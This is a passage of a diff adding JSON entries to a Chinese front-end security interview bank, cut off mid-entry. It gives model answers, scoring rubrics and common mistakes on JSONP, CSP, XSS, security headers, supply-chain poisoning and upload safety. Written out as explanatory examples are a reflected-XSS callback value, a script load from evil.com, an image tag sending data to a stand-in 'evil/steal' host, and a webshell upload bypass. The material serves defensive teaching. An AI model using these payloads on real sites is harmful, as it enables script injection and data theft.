+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：JSONP 允许任意回调执行，存在 XSS 和数据泄露、回调函数名可能被污染 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 回调名直接用请求参数拼进响应体不校验字符集——`callback=alert(1)//` 即反射型 XSS，且响应类型是 JavaScript，浏览器照单执行。\n- JSONP 接口返回登录用户的敏感数据又不校验 Origin/Referer——任意站点都能跨域读走，相当于主动实现的 CSRF 读接口。\n- 新系统还在用 JSONP 解决跨域——CORS 已全覆盖现代浏览器，继续用 JSONP 等于主动放弃所有安全控制。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> JSONP 允许任意回调执行，存在 XSS 和数据泄露；回调函数名可能被污染；替代；如果必须使用，校验回调名白名单、CSP 限制；避免传输敏感数据。同时要避免无限制使用 JSONP。\n\n---\n\n<a id=\"FB-31-CO-R-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-011"
+    },
+    {
+      "id": "FB-31-CO-R-001",
+      "title": "前端零信任安全架构实践",
+      "type": "CO",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "零信任",
+        "前端",
+        "身份",
+        "验证",
+        "最小权限"
+      ],
+      "frequency": "low",
+      "duration": "8-15 分钟",
+      "description": "请说明零信任理念如何应用到前端架构。",
+      "answer": "零信任的核心是\"永不信任、始终验证\"：不因为请求来自内网/已登录设备/自家前端就放行，每个请求都独立认证、鉴权、审计。映射到前端架构：\n\n1. **前端代码不可信原则**：架构设计假设 bundle 会被反编译、改包重发。所以——密钥不进前端；权限判断不做在前端；业务规则后端必验；混淆/加密只是提高门槛，不是防线。\n2. **每次请求带身份**：所有 API 调用携带短效凭证（Access Token 分钟级），网关拦截无凭证请求；Token 绑定设备指纹/会话上下文，异地复用触发风控。\n3. **最小权限**：按角色下发权限点，前端只拿到自己需要的接口权限与数据范围；管理后台与 C 端应用权限体系隔离（微分段思想）。\n4. **持续验证**：不是登录一次管一天——敏感操作二次认证；异常行为（短时间大量导出、异地登录、UA 突变）触发阶梯风控（验证码 → 强制下线 → 冻结）。\n5. **全链路可观测**：关键操作审计日志（谁、何时、对什么数据、做了什么），前端埋点配合但以后端日志为准。\n6. **BFF/网关收口**：前端不直连微服务，BFF 统一鉴权、限流、审计，缩小暴露面。\n\n落地顺序：先统一身份（SSO + MFA）与短效凭证，再做接口级鉴权与审计，最后上行为风控。零信任是持续演进，不是一次性项目。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：永不信任，始终验证、前端默认不可信，后端做最终鉴权 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 把零信任理解成\"多加几个验证码/MFA 弹窗\"——它是架构原则（任何请求都验证），不是交互补丁。\n- 内网管理系统认为\"在内网就安全\"而不做鉴权——零信任恰恰否定网络位置信任，内网横向移动是真实攻击路径。\n- 依赖代码混淆、加密打包来\"保护前端逻辑\"——混淆只能拖延分析，把安全建立在混淆上就是建立在沙子上。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 永不信任，始终验证；前端默认不可信，后端做最终鉴权；最小权限；持续验证；微分段；假设前端代码可被逆向，不存放机密。同时要避免前端做最终安全决策。\n\n---\n\n<a id=\"FB-31-SE-A-009\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-R-001"
+    },
+    {
+      "id": "FB-31-SE-A-009",
+      "title": "前端如何应对供应链投毒事件",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "供应链",
+        "投毒",
+        "npm",
+        "响应",
+        "回滚"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明发现依赖包被投毒后的应急响应。",
+      "answer": "参考 ua-parser-js、event-stream 等真实事件，应急分五步：\n\n1. **确认与定级**：收到 SCA 告警/社区通报后，用 SBOM + lockfile 反查\"哪些项目、哪些版本、哪些环境\"受影响；评估恶意行为类型（窃密？勒索？注入？）定级。\n2. **止血**：\n   - 锁定版本：`resolutions`/registry 层钉死回安全版本，拉黑恶意版本号；\n   - CI/CD 冻结相关项目的构建发布，防止恶意代码继续进产物；\n   - 线上已发布含毒版本：立即回滚到上一个干净产物；同时在 CSP/WAF 侧封禁恶意代码的外联域名（投毒代码通常要外传数据），切断已部署实例的外泄通道。\n3. **影响排查**：审计受影响版本的构建产物与运行时行为（新增哪些网络请求、读写哪些文件）；**凡恶意代码可能接触到的密钥一律轮换**（CI 凭据、部署密钥、npm token）；检查近时段发布记录。\n4. **恢复**：从干净缓存/私有 registry 重装依赖，重新构建部署；复测核心链路。\n5. **复盘**：为什么没被挡住（装依赖无审批？lockfile 形同虚设？postinstall 无管控？）→ 补门禁：依赖准入审批、`--ignore-scripts`、私有 registry 代理、构建产物签名校验。\n\n关键认知：投毒事件里\"升级依赖\"只是动作之一，**产物审计和密钥轮换**才是决定损失上限的动作。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：立即锁定或移除恶意依赖版本、回滚到上一安全版本并发布 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 发现投毒后只 `npm update` 升到修复版就宣布完事——已发布的含毒产物还在线上跑，可能已窃取的密钥也没轮换。\n- 没有 SBOM/lockfile 管理，通报来了回答不了\"我们到底用没用这个包\"，排查靠全公司挨个问。\n- 只盯前端项目忘了 CI 环境——恶意 postinstall 脚本跑在 CI 上，偷的是部署凭据，影响比页面投毒更大。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 立即锁定或移除恶意依赖版本；回滚到上一安全版本并发布；审计受影响代码和构建产物；检查是否有密钥泄露或异常网络请求；建立依赖白名单和审批流程；事后复盘更新 SCA 策略。同时要避免继续等待官方修复。\n\n---\n\n<a id=\"FB-31-CO-P-005\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-009"
+    },
+    {
+      "id": "FB-31-CO-P-005",
+      "title": "什么是安全标头及其前端价值",
+      "type": "CO",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "安全标头",
+        "HSTS",
+        "CSP",
+        "X-Frame",
+        "XSS-Protection"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请列举常见的 HTTP 安全响应头及作用。",
+      "answer": "常见安全响应头及价值（按防护对象分组）：\n\n传输与连接：\n- **`Strict-Transport-Security`**：`max-age=63072000; includeSubDomains; preload`——强制 HTTPS，防 SSL Stripping 降级攻击。\n\n内容与注入：\n- **`Content-Security-Policy`**：限制脚本/样式/连接来源，XSS 纵深防御核心。\n- **`X-Content-Type-Options: nosniff`**：禁 MIME 嗅探，防\"文本文件被当 HTML 执行\"。\n\n嵌入与跨域：\n- **`X-Frame-Options`** / CSP **`frame-ancestors`**：防点击劫持，后者是现代方案。\n- **`Cross-Origin-Opener-Policy: same-origin`**：隔离 browsing context，防跨窗口句柄滥用。\n- **`Cross-Origin-Embedder-Policy` + `Cross-Origin-Resource-Policy`**：跨域资源加载控制，也是启用 SharedArrayBuffer 的前提。\n\n信息泄露：\n- **`Referrer-Policy`**：如 `strict-origin-when-cross-origin`，控制跳转时 Referer 带多少信息，防 URL 内敏感参数外泄。\n- **`Cache-Control: no-store`**：敏感页面（账单、个人信息）禁止缓存，防共享设备泄露。\n\n能力收敛：\n- **`Permissions-Policy`**：按需关闭 `camera`、`microphone`、`geolocation`、`payment` 等，防第三方脚本调用敏感 API。\n\n已废弃注意：`X-XSS-Protection` 已被主流浏览器移除支持，历史上还引入过信息泄露问题，应显式设为 `0` 并靠 CSP。\n\n前端价值：安全头是\"低成本高覆盖\"的基线防御，网关统一配置一处、全站受益；但每加一个头都要评估对存量业务的影响（如 COEP 会拦未声明的跨域资源）。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：HSTS、CSP 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 还在配置 `X-XSS-Protection: 1; mode=block`——该头已被废弃且历史上引入过信息泄露问题，正确做法是设为 `0` 并用 CSP 替代。\n- 试图用 `<meta>` 标签配置 HSTS、X-Frame-Options——这些头只在 HTTP 响应头中生效，meta 方式仅 CSP 等少数指令支持。\n- 只配 CSP 其他一概不管：Referrer-Policy、Permissions-Policy、nosniff 这些\"一行配置\"的便宜防御全部缺席。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> HSTS；CSP；X-Frame-Options / CSP frame-ancestors；X-Content-Type-Options；Referrer-Policy；Permissions-Policy。同时要避免安全头配置错误导致功能异常。\n\n---\n\n<a id=\"FB-31-SE-A-010\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-P-005"
+    },
+    {
+      "id": "FB-31-SE-A-010",
+      "title": "前端日志中的隐私合规",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "隐私",
+        "GDPR",
+        "个人信息",
+        "日志",
+        "脱敏"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明前端日志采集如何避免隐私合规风险。",
+      "answer": "前端日志/埋点的隐私风险在于：采集通道多（行为埋点、性能监控、错误监控、请求日志），数据一旦出浏览器就进入第三方或数仓，撤回成本极高。\n\n典型风险点：\n- **URL 上报**：页面 URL 含用户 ID、订单号甚至 token，被性能监控全量采集。\n- **错误堆栈夹带**：报错时把 store 快照、表单内容、localStorage 一起上报。\n- **请求日志**：body 里的手机号、身份证明文进日志平台。\n- **可关联标识**：用户 ID 明文贯穿埋点与日志，可回溯到自然人的行为轨迹（个保法意义上的\"个人信息\"无疑）。\n\n合规实践：\n1. **字段白名单**：埋点/日志只采声明过的字段，禁止\"全量对象序列化上报\"；URL 参数做脱敏（`/\\/user\\/\\d+/` → `/user/:id`）。\n2. **脱敏与假名化**：手机号中间四位打码；用户标识用哈希/内部 ID，不用手机号/身份证直连。\n3. **同意管理**：非必要埋点在用户同意前不加载不上报；撤回同意后停止并清理。\n4. **存储期限**：日志设 TTL（如 90 天）到期自动清；访问权限最小化 + 访问审计。\n5. **第三方 SDK**：评审其上报内容，合同约束数据用途，注意数据出境合规。\n6. **错误监控特例**：sourcemap 只传私有平台；面包屑（breadcrumb）过滤输入框内容。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：不上传姓名、手机号、身份证、地址等 PII、用户 ID 做哈希或假名化 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 埋点直接上报完整页面 URL 和 document.title——订单号、手机号尾号全在里面，第三方分析平台成了 PII 集散地。\n- 错误监控把 Vuex/Redux 全量 state 当上下文上报，用户表单输入、localStorage 内容随之进了 Sentry。\n- 日志\"先存着以后可能有用\"无 TTL——违反存储期限最小化原则，且数据越多，泄露时的赔偿基数越大。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 不上传姓名、手机号、身份证、地址等 PII；用户 ID 做哈希或假名化；地理位置等敏感信息需授权和最小化；遵守 GDPR、CCPA、个保法等法规；提供用户删除和导出数据的机制。同时要避免日志明文记录用户输入。\n\n---\n\n<a id=\"FB-31-CO-B-014\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-010"
+    },
+    {
+      "id": "FB-31-CO-B-014",
+      "title": "HTTPS 与混合内容安全",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "HTTPS",
+        "混合内容",
+        "安全",
+        "资源"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请解释什么是混合内容及其风险。",
+      "answer": "混合内容（Mixed Content）：HTTPS 页面里通过 HTTP 加载子资源。风险是中间人可以篡改这些明文传输的资源——改一张图片是小事，改一个 JS 文件就拿到了整个 HTTPS 页面的控制权，HTTPS 形同虚设。\n\n两类及浏览器行为：\n- **主动混合内容（active）**：`<script>`、`<link rel=stylesheet>`、XHR/fetch、iframe。危害大，浏览器**直接阻止**加载，表现为功能失效（接口发不出去、脚本报错）。\n- **被动混合内容（passive）**：`<img>`、`<audio>`、`<video>`。仍可被篡改/用于追踪；浏览器从\"仅警告\"逐步升级为**自动改写为 HTTPS，失败则阻止**。\n\n前端排查与治理：\n1. **构建期**：禁止代码里写死 `http://` 资源；CDN/静态资源域名统一收口为 https。\n2. **CSP 辅助**：`upgrade-insecure-requests` 让浏览器自动把页面内 http 子资源升级为 https——老系统改造利器。\n3. **监控**：CSP 报告 + DevTools Console 警告 + 线上资源协议巡检。\n4. **第三方资源**：服务商不支持 HTTPS 的坚决换掉，没有例外——一个 http 脚本就是整个站点的后门。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：HTTPS 页面加载 HTTP 资源称为混合内容、被动混合内容 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 主站上了 HTTPS，接口和静态资源还写 `http://`，主动混合内容被浏览器拦截后，把\"请求发不出去\"当 bug 排查半天。\n- 认为\"图片走 http 无所谓\"——被动混合内容同样可被中间人替换（钓鱼图、二维码调包）并用于用户追踪。\n- 第三方 SDK 只提供 http 地址，为接进去在 CSP/nginx 上放行混合内容——等于在 HTTPS 防线上主动开口子。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> HTTPS 页面加载 HTTP 资源称为混合内容；被动混合内容；主动混合内容；现代浏览器会阻止主动混合内容；前端应确保所有资源 HTTPS。同时要避免主站 HTTPS 但资源 HTTP。\n\n---\n\n<a id=\"FB-31-SE-A-011\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-014"
+    },
+    {
+      "id": "FB-31-SE-A-011",
+      "title": "前端密钥管理",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "密钥",
+        "安全",
+        "环境变量",
+        "构建",
+        "泄露"
+      ],
+      "frequency": "high",
+      "duration": "5-8 分钟",
+      "description": "请说明前端如何管理 API 密钥等敏感配置。",
+      "answer": "核心原则一句话：**任何打包进前端的值都是公开的**。Webpack/Vite 的环境变量（`VITE_`、`REACT_APP_` 前缀）会被内联进 bundle，`.env` 文件对前端只是配置来源，毫无保密性。\n\n正确的密钥分层：\n1. **绝不进前端的**：数据库密码、云服务 Secret Key、支付私钥、第三方 API 私钥——只能在服务端，前端需要时由 BFF 代理调用，密钥不出服务端边界。\n2. **可以放前端的\"公开 Key\"**：地图 JS API Key、Sentry DSN、统计 SDK Key——设计上就是公开的，但必须配限制：域名白名单（referer 限制）、配额与频率限制、权限最小化（只读）。即使被扒走，攻击者也只能在你的域名限制内使用，损失可控。\n3. **用户级短期凭证**：登录后服务端下发短效 Token（内存/HttpOnly Cookie）——这是前端唯一应该持有的\"密钥形态\"。\n\n工程措施：\n- pre-commit + CI 双层 secret 扫描（gitleaks/truffleHog），密钥进不了仓库；\n- 仓库历史一旦出现过密钥：立即吊销轮换，再清洗历史（该密钥一律视为已泄露）；\n- 构建产物做密钥特征串扫描（grep 产物确认无泄露），做成 CI 门禁；\n- 前端不打印配置对象到 console。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：敏感密钥不应写在前端代码、通过 BFF 代理需要密钥的请求 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 把云服务 Secret Key 写进 `.env.production` 再 `VITE_` 注入——构建后全世界都能从 bundle 里抠出来，对象存储被薅空的事故多源于此。\n- 地图/统计类公开 Key 不配域名白名单和配额，被第三方站点盗用刷量，账单暴涨。\n- 密钥泄露后只删代码发新版——git 历史、CI 缓存、旧产物 CDN 副本里都在；正确顺序是先吊销轮换再清理。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 敏感密钥不应写在前端代码；通过 BFF 代理需要密钥的请求；使用短有效期 token；构建时注入非敏感配置；扫描提交防止密钥泄露。同时要避免API key 硬编码。\n\n---\n\n<a id=\"FB-31-CO-A-015\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-011"
+    },
+    {
+      "id": "FB-31-CO-A-015",
+      "title": "XSS 与 CSP 的关系",
+      "type": "CO",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "XSS",
+        "CSP",
+        "内容安全策略",
+        "防御"
+      ],
+      "frequency": "high",
+      "duration": "3-5 分钟",
+      "description": "请说明 CSP 在 XSS 防御中的作用。",
+      "answer": "关系一句话：**输出编码治本，CSP 兜底，两者是纵深防御的不同层，不是替代关系。**\n\n- **XSS 是漏洞本身**：恶意数据进入了可执行上下文。根治方法是不让它进——输出编码、净化、避免危险 API。这层失效，漏洞就成立。\n- **CSP 是缓解层（mitigation）**：它假设 XSS 漏洞**已经发生**，通过限制脚本来源让注入的脚本执行不了、数据传不出去：\n  - 禁内联脚本（无 `unsafe-inline`）→ 注入的 `<script>alert(1)</script>` 和 `onerror=` 事件处理器直接不跑；\n  - `script-src` 白名单 → `<script src=\"https://evil.com/x.js\">` 加载被拦；\n  - `connect-src`/`img-src` 收敛 → 即使执行了，数据也难外传。\n- **CSP 挡不住的情况**：利用白名单内脚本的 Gadget（JSONP 接口、旧版 AngularJS 模板）构造 DOM XSS；不需要执行新脚本的窃取（CSS 注入、读已渲染内容）；`unsafe-inline`/宽白名单的自残配置。\n- **配套机制**：`strict-dynamic` + nonce 让受信脚本的子加载受信；Trusted Types 把 DOM sink 纳入策略；report 上报发现攻击尝试。\n\n表达重点：说清\"CSP 不改变 XSS 漏洞是否存在，只改变漏洞的利用成功率\"，并强调输出编码永远是第一优先级——CSP 配错了是纸墙，编码做对了才是墙。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：CSP 限制页面可执行脚本的来源、即使存在 XSS 注入，CSP 可阻止执行 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 认为\"配了 CSP 就可以不做输出编码\"——CSP 有 Gadget、`unsafe-inline` 误配、兼容差异等大量失效场景，编码缺失的漏洞依然存在。\n- CSP 里 `script-src 'unsafe-inline'` 然后宣称\"有 CSP 防 XSS\"——这条配置恰好放行了注入型 XSS 最依赖的执行方式。\n- 只配 `script-src` 不配 `connect-src`/`img-src`——脚本执行被拦不代表安全，注入一张 `<img src=//evil/steal?c=...>` 照样把数据带走。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> CSP 限制页面可执行脚本的来源；即使存在 XSS 注入，CSP 可阻止执行；default-src、script-src 是关键指令；report-only 模式先观察；CSP 是纵深防御，不是唯一手段。同时要避免CSP 配置 unsafe-inline。\n\n---\n\n<a id=\"FB-31-SE-A-012\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-A-015"
+    },
+    {
+      "id": "FB-31-SE-A-012",
+      "title": "CSP report-only 模式的价值",
+      "type": "SE",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "report-only",
+        "安全",
+        "部署"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "请解释为什么 CSP 要先 report-only。",
+      "answer": "`Content-Security-Policy-Report-Only` 与正式 CSP 同语法，但只上报不拦截。它解决了 CSP 落地的最大矛盾：**策略太松没意义，太紧会误伤业务，而你事先不知道边界在哪**。\n\n具体价值与用法：\n1. **零风险摸底**：全量收集线上真实违规报告（`document-uri`、`blocked-uri`、`violated-directive`、`source-file`、`line-number`），据此画出\"页面实际需要哪些资源来源\"的清单，比拍脑袋配白名单可靠得多。\n2. **灰度验证**：先对小流量/内部环境下发 report-only 策略，报告收敛后再切 enforce，避免\"一上 CSP 支付挂了\"的事故。\n3. **双头并行**：report-only 与正式头可共存——正式头维持当前基线，report-only 试跑更严格的新策略，实现策略渐进收紧。\n4. **长期哨兵**：enforce 后也保留上报（正式头同样带 report-to），第三方脚本更新、业务新引入资源、攻击者注入尝试都会在报告里留痕。\n\n工程注意：\n- 上报端点要做采样、聚合、限流——违规量大时报告本身就是流量攻击面（攻击者可故意触发海量违规刷爆端点）。\n- 报告要有人看：接告警、建看板，report-only 长期不分析等于没开。\n- 转 enforce 的标准：连续 N 天无新增\"非预期\"违规，业务回归通过。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：避免直接 enforcing 导致功能异常、收集违规报告，发现内联脚本等 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- report-only 开了半年从不看报告、不转 enforce——摸底期无限延长，防护力始终为零，只是收集了一堆日志成本。\n- 上报端点无鉴权无限流，被恶意构造的违规请求刷爆存储和带宽，监控机制本身变成攻击面。\n- report-only 环境的策略和 enforce 环境不一致（灰度环境的域名与生产不同），切换后大面积误拦，白验证一场。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 避免直接 enforcing 导致功能异常；收集违规报告，发现内联脚本等；逐步修复后再启用 enforcing；降低上线风险；可监控第三方脚本违规。同时要避免直接 enforcing。\n\n---\n\n<a id=\"FB-31-SC-A-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-A-012"
+    },
+    {
+      "id": "FB-31-SC-A-001",
+      "title": "前端上传文件安全",
+      "type": "SC",
+      "level": "A",
+      "levelName": "进阶",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级"
+      ],
+      "tags": [
+        "文件上传",
+        "安全",
+        "类型",
+        "病毒",
+        "沙箱"
+      ],
+      "frequency": "medium",
+      "duration": "5-8 分钟",
+      "description": "请说明前端文件上传的安全注意事项。",
+      "answer": "按链路逐层设计，每层都假设上层可能被绕过：\n\n前端层（体验闸，可绕过但提升安全性与体验）：\n- `accept` 属性 + JS 校验扩展名/MIME 白名单；大小超限直接拦截并提示；\n- 预览用 `URL.createObjectURL(file)`，绝不把文件内容读出来插 DOM；\n- 分片上传校验分片总数与总大小，防资源耗尽。\n\n传输层：HTTPS；大文件直传对象存储用**预签名 URL**（服务端签发、限时、限定 Content-Type 与大小）——避免文件流过应用服务器，也避免把存储凭证给前端。\n\n服务端层（真正的安全闸）：\n1. 魔数校验真实文件类型（扩展名和 MIME 都可伪造）；\n2. 图片用 sharp 等重新编码，剥离嵌入 payload 与 EXIF 隐私信息；\n3. 文件名重命名为 UUID，不信任原始文件名（路径穿越 `../`）；\n4. 异步杀毒扫描（ClamAV），扫描通过前文件不可被访问；\n5. 大小与频率限流。\n\n存储与访问层：\n- 上传内容放**独立域名的对象存储**（与主站 Cookie 隔离），文件里的 HTML/JS 被直接访问时在另一个源，够不到主站会话；\n- 非图片类型强制 `Content-Disposition: attachment` + `X-Content-Type-Options: nosniff`，禁止浏览器内渲染；\n- 私有文件用短时签名 URL 授权访问；\n- SVG 特殊对待：可内嵌脚本，要么禁传要么净化后按不可信 HTML 处理。\n\n监控：异常上传量告警；定期抽样审计存量文件。",
+      "scoring": "- 问题理解与分析（35%）：是否抓住核心矛盾\n- 方案设计（45%）：校验扩展名和 MIME 类型白名单、限制文件大小 等关键点\n- 落地与优化（20%）：是否考虑监控、回滚、演进",
+      "mistakes": "- 只有前端 `accept` 校验，服务端不验魔数——`shell.php` 改名 `shell.jpg` 加伪造 Content-Type 轻松绕过，前端校验对攻击者零约束力。\n- 用户上传的 HTML/SVG 存到主站同域目录并可直链访问——打开即在主站源下执行脚本，存储型 XSS 直达。\n- 把对象存储的永久读写凭证下发给前端做直传，而不是服务端签发的限时预签名 URL——凭证泄露后整个 bucket 被任意写入。",
+      "followUps": "- 如果候选人答对了，可追问：能否举一个你实际项目中遇到的具体例子，并说明当时的取舍？\n- 如果候选人答错了，可引导：如果从“稳定性、可维护性、性能”三个维度再看，你还会补充哪些点？",
+      "related": "- 暂无",
+      "resources": "- [OWASP Top 10](https://owasp.org/www-project-top-ten/)\n- [MDN Web Security](https://developer.mozilla.org/en-US/docs/Web/Security)",
+      "oralAnswer": "> 校验扩展名和 MIME 类型白名单；限制文件大小；图片做服务端重新编码；避免直接展示用户上传文件；敏感文件类型禁止上传。同时要避免只依赖前端校验。\n\n---\n\n<a id=\"FB-31-CO-P-006\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SC-A-001"
+    },
+    {
+      "id": "FB-31-CO-P-006",
+      "title": "HSTS 与前端安全",
+      "type": "CO",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "高级",
+        "专家"
+      ],
+      "tags": [
+        "HSTS",
+        "HTTPS",
+        "安全",
+        "预加载"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "请说明 HSTS 的作用和配置注意事项。",
